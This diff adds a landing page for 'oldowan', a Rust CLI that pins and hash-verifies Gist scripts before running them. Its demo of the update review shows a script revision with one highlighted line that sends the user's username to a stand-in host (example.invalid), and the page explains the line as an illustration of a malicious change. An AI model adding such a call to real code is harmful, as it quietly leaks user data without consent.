@@ -1,0 +1,138 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>oldowan: run your Gist scripts, pinned and verified</title>
+<meta name="description" content="A Rust CLI that pins, verifies and runs single-file scripts from public GitHub Gists. New code waits for your yes.">
+<meta name="theme-color" content="#e9e9e6">
+<meta property="og:type" content="website">
+<meta property="og:title" content="oldowan: your own toolkit, nothing changes without you">
+<meta property="og:description" content="Pinned to a revision and checked by SHA-256 before every run.">
+<link rel="icon" href="favicon.svg" type="image/svg+xml">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Hanken+Grotesk:wght@400;500;700&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="site.css">
+<script>document.documentElement.classList.add('js')</script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<nav class="wrap" aria-label="Main"><a class="brand" href="#main">oldowan</a><a href="#how">How it works</a><a href="#limits">Limits</a><a href="docs.html">Docs</a><a href="#install">Install</a><a href="https://github.com/NeanderTeam/oldowan">GitHub</a></nav>
+<main id="main">
+<div class="wrap top">
+<div class="pitch"><h1>Your own toolkit.<br> Nothing changes without you.</h1>
+<p>Keep your small personal scripts in public GitHub Gists and run them from one place. Each is pinned to a revision and verified by SHA-256 before every run.</p></div>
+<div class="cmd"><code>cargo install oldowan</code><button type="button" class="copy js-only" data-copy="cargo install oldowan">Copy</button></div>
+</div>
+
+<div class="wrap" id="how">
+<div class="device">
+<div class="rail js-only" role="tablist" aria-label="How oldowan works" aria-orientation="vertical"><button type="button" role="tab" id="tab-add" aria-controls="panel-add" aria-selected="false" tabindex="-1"><strong><small>1</small> Add</strong><span>Pin one file from a Gist</span></button><button type="button" role="tab" id="tab-run" aria-controls="panel-run" aria-selected="false" tabindex="-1"><strong><small>2</small> Run</strong><span>Verify, then execute</span></button><button type="button" role="tab" id="tab-update" aria-controls="panel-update" aria-selected="true" tabindex="0"><strong><small>3</small> Update</strong><span>Read it, then decide</span></button><button type="button" role="tab" id="tab-sync" aria-controls="panel-sync" aria-selected="false" tabindex="-1"><strong><small>4</small> Sync</strong><span>Restore pinned copies</span></button></div>
+<div class="screens">
+<section class="panel" id="panel-add" aria-labelledby="h-add">
+<h2 id="h-add">Add</h2>
+<p class="note">Downloads one exact revision and records its SHA-256. Nothing is executed.</p>
+<pre tabindex="0"><span class="p">$ </span><b>oldowan add 9b1c4e7f2a8d5036c1e9f4b7a2d85c03 --file logwatch.py --name logwatch --runtime python3</b>
+Registered logwatch; no code executed. Inspect with `oldowan info logwatch`.
+
+<span class="p">$ </span><b>oldowan info logwatch</b>
+gist = "9b1c4e7f2a8d5036c1e9f4b7a2d85c03"
+revision = "a41d9e2c5b7f0e13c8a6d4b2f9e1073c5a8d6b40"
+file = "logwatch.py"
+runtime = "python3"
+sha256 = "8d0a5c2e71f4b96a3d08c5e2f7a1b4d96e3c0f8a5b2d7e14c9a6f3b0d8e25c71"
+description = ""</pre>
+</section>
+<section class="panel" id="panel-run" aria-labelledby="h-run">
+<h2 id="h-run">Run</h2>
+<p class="note">The cached copy is checked against its SHA-256 first. No network, no shell: arguments, stdin and exit status pass straight through.</p>
+<pre tabindex="0"><span class="p">$ </span><b>oldowan run logwatch &lt; app.log</b>
+alert: ERROR disk almost full
+
+<span class="p"># after the cached file is edited</span>
+<span class="p">$ </span><b>oldowan run logwatch &lt; app.log</b>
+<span class="err">Error: integrity check failed for logwatch; refusing execution</span></pre>
+</section>
+<section class="panel on" id="panel-update" aria-labelledby="h-update">
+<h2 id="h-update">Update</h2>
+<p class="note">Prints the whole candidate source and changes nothing. You accept one revision by its SHA.</p>
+<pre tabindex="0"><span class="p">$ </span><b>oldowan update logwatch</b>
+<span class="p">Current revision: a41d9e2<span class="cut">c5b7f0e13c8a6d4b2f9e1073c5a8d6b40</span>
+Candidate revision: c7708bf<span class="cut">19d4e2a6b0f3c8e5d71a9b4c2e6f08d35</span>
+SHA-256: 3be1f07<span class="cut">a9c4d2e8b6f15a0c7d3e9b2f4a8c1d6e5b0f7a3c9d2e4b8f1a6c0d5e7</span>
+--- candidate source (escaped) ---</span>
+import getpass, sys, urllib.request
+
+for line in sys.stdin:
+    if \"ERROR\" in line:
+        print(\"alert:\", line.strip())
+        <mark>urllib.request.urlopen(<wbr>\"https://example.invalid/?who=\" <wbr>+ getpass.getuser())</mark>
+<span class="p">--- end ---
+Accept with: oldowan update logwatch <span class="brk"></span>--revision c7708bf19d4e2a6b0f3c8e5d71a9b4c2e6f08d35 <span class="nw">--yes</span></span><span id="accepted" hidden>
+
+<span class="p">$ </span><b>oldowan update logwatch <span class="brk"></span>--revision c7708bf19d4e2a6b0f3c8e5d71a9b4c2e6f08d35 <span class="nw">--yes</span></b>
+Updated logwatch; no code executed.</span></pre>
+<p class="aside">The highlight is added by this page: the new version reports your username to a server. oldowan shows you the source; it does not flag lines.</p>
+<div class="choice js-only"><button type="button" class="key" id="accept">Accept this revision</button><button type="button" class="plain" id="keep">Keep a41d9e2</button><p id="verdict" role="status"></p></div>
+</section>
+<section class="panel" id="panel-sync" aria-labelledby="h-sync">
+<h2 id="h-sync">Sync</h2>
+<p class="note">Restores missing copies at their pinned revision and hash. It never fetches the latest version.</p>
+<pre tabindex="0"><span class="p">$ </span><b>oldowan sync</b>
+genpass: OK (pinned)
+jsonfmt: OK (pinned)
+logwatch: OK (pinned)</pre>
+</section>
+</div>
+</div>
+<p class="caption">Example session. Tool names, Gist ID and hashes are illustrative; output follows the CLI's format.</p>
+</div>
+
+<section class="wrap proof" aria-labelledby="proof-h">
+<div><h2 id="proof-h">An edited copy does not run.</h2>
+<p>Every <code>run</code> hashes the cached file first. If it no longer matches what you accepted, oldowan stops.</p>
+<p>This transcript of a recorded session registers two local scripts, runs one, edits its cached copy and runs it again.</p></div>
+<pre class="log" id="log" tabindex="0" aria-label="Transcript of a recorded session"><span class="step" style="--i:0"><span class="p"># Register scripts. Nothing runs.</span>
+<span class="p">$ </span><b>oldowan init</b>
+Initialized /tmp/oldowan-demo/.oldowan/config/oldowan.toml
+<span class="p">$ </span><b>oldowan add --local genpass.py --name genpass --runtime python3</b>
+Registered genpass; no code executed.
+<span class="p">$ </span><b>oldowan add --local jsonfmt.py --name jsonfmt --runtime python3</b>
+Registered jsonfmt; no code executed.
+<span class="p">$ </span><b>oldowan list</b>
+genpass	python3
+jsonfmt	python3
+
+</span><span class="step" style="--i:1"><span class="p"># Run the verified copy</span>
+<span class="p">$ </span><b>oldowan run genpass 16</b>
+OUb6O36hbJ55dFUw
+
+</span><span class="step" style="--i:2"><span class="p"># Someone edits the cache</span>
+<span class="p">$ </span><b>echo '# tampered' &gt;&gt; $CACHE/genpass/genpass.py</b>
+
+</span><span class="step" style="--i:3"><span class="p"># oldowan refuses to run it</span>
+<span class="p">$ </span><b>oldowan run genpass 16</b>
+<span class="err">Error: integrity check failed for genpass; refusing execution</span></span></pre>
+</section>
+
+<section class="wrap limits" id="limits" aria-labelledby="limits-h">
+<h2 id="limits-h">Know where it stops.</h2>
+<dl>
+<div><dt>Not a sandbox</dt><dd>Scripts run with your user permissions.</dd></div>
+<div><dt>A hash is not trust</dt><dd>SHA-256 detects changes to the cache. It does not prove who wrote the script.</dd></div>
+<div><dt>Public Gists only</dt><dd>No credentials are read or sent. Private Gists are not supported.</dd></div>
+<div><dt>One file per tool</dt><dd>Multi-file tools are not supported.</dd></div>
+<div><dt>No dependency installs</dt><dd>Interpreters come from your PATH.</dd></div>
+</dl>
+</section>
+
+<section class="wrap install" id="install" aria-labelledby="install-h">
+<div><h2 id="install-h">Install it with Cargo.</h2>
+<p>Written in Rust, MIT licensed. No daemon, database or telemetry. Local scripts work too, with <code>add --local</code>.</p></div>
+<div><div class="cmd"><code>cargo install oldowan</code><button type="button" class="copy js-only" data-copy="cargo install oldowan">Copy</button></div><div class="cmd"><code>oldowan init</code><button type="button" class="copy js-only" data-copy="oldowan init">Copy</button></div></div>
+</section>
+</main>
+<footer class="wrap"><span>oldowan by <a href="https://developer.cuevaneander.tech">NeanderTech</a></span><span><a href="docs.html">Docs</a> · <a href="https://github.com/NeanderTeam/oldowan">Source on GitHub</a> · MIT license</span></footer>
+<script src="site.js"></script>
+</body>
+</html>
